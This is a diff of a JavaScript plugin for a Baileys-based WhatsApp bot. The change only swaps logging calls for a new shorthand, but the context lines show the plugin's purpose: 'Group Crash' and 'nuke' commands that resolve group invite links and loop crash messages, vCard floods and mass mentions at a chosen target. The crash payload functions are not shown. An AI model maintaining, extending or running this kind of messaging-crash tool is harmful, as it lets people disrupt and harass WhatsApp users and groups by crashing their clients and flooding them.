@@ -6,7 +6,14 @@
  */
 
 import { delay } from "@whiskeysockets/baileys";
-import logger from "../utils/logger.js";
+import { logger } from "../utils/logger.js";
+
+// logger shorthands mapped to actual methods
+const log = {
+  bug: (...a) => logger.info(...a),
+  ok:  (...a) => logger.success(...a),
+  err: (...a) => logger.error(...a),
+};
 
 // ════════════════════════════════════════════════════════════
 //  COOLDOWN
@@ -346,7 +353,7 @@ export const pluginName = {
         const code = link.split("chat.whatsapp.com/")[1].trim();
         const info = await sock.groupGetInviteInfo(code);
         const gJid = info.id;
-        logger.bug(`group → ${gJid} x${n}`);
+        log.bug(`group → ${gJid} x${n}`);
         await ctx.reply(attackUI("Group Crash", "👥", info.subject, n, "Multi-method group attack"));
         for (let i = 0; i < n; i++) {
           await sendCrash(sock, gJid, 3);
@@ -358,7 +365,7 @@ export const pluginName = {
         await ctx.react("✅");
         return ctx.reply(doneUI("Group Crash", "👥", info.subject, n));
       } catch (e) {
-        logger.err("group:", e.message);
+        log.err("group:", e.message);
         await ctx.react("❌");
         return ctx.reply(errUI(e.message));
       }
@@ -385,7 +392,7 @@ export const pluginName = {
 
     try {
       await ctx.react("⏳");
-      logger.bug(`${sub} → ${target} x${n}`);
+      log.bug(`${sub} → ${target} x${n}`);
       await ctx.reply(attackUI(label, icon, display, n, note));
 
       switch (sub) {
@@ -438,7 +445,7 @@ export const pluginName = {
         case "nuke": {
           const r = Math.min(n, 10);
           for (let i = 0; i < r; i++) {
-            logger.bug(`💥 nuke round ${i + 1}/${r}`);
+            log.bug(`💥 nuke round ${i + 1}/${r}`);
             await sendCrash(sock, target, 5);
             await sendVcard(sock, target, 1);
             await sendMention(sock, target, 2);
@@ -455,10 +462,10 @@ export const pluginName = {
 
       await ctx.react("✅");
       await ctx.reply(doneUI(label, icon, display, n));
-      logger.ok(`${sub} done → ${target}`);
+      log.ok(`${sub} done → ${target}`);
 
     } catch (e) {
-      logger.err(`bug ${sub}:`, e.message);
+      log.err(`bug ${sub}:`, e.message);
       await ctx.react("❌");
       await ctx.reply(errUI(e.message));
     }
